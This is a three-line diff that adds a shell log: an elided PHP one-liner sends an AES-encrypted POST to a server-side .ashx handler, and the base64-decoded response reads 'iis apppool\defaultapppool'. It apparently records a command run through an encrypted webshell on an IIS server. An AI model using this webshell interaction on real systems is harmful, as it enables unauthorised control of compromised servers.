@@ -1,0 +1,3 @@
+$ php -r '<raw AES-128-CBC(IV=key) POST gen_aspx_rand.ashx> ... base64_decode(trim($resp))'   # 变体响应=base64(输出) 直解
+RAW RESP: aWlzIGFwcHBvb2xcZGVmYXVsdGFwcHBvb2wNCg==
+B64 DECODE: iis apppool\defaultapppool
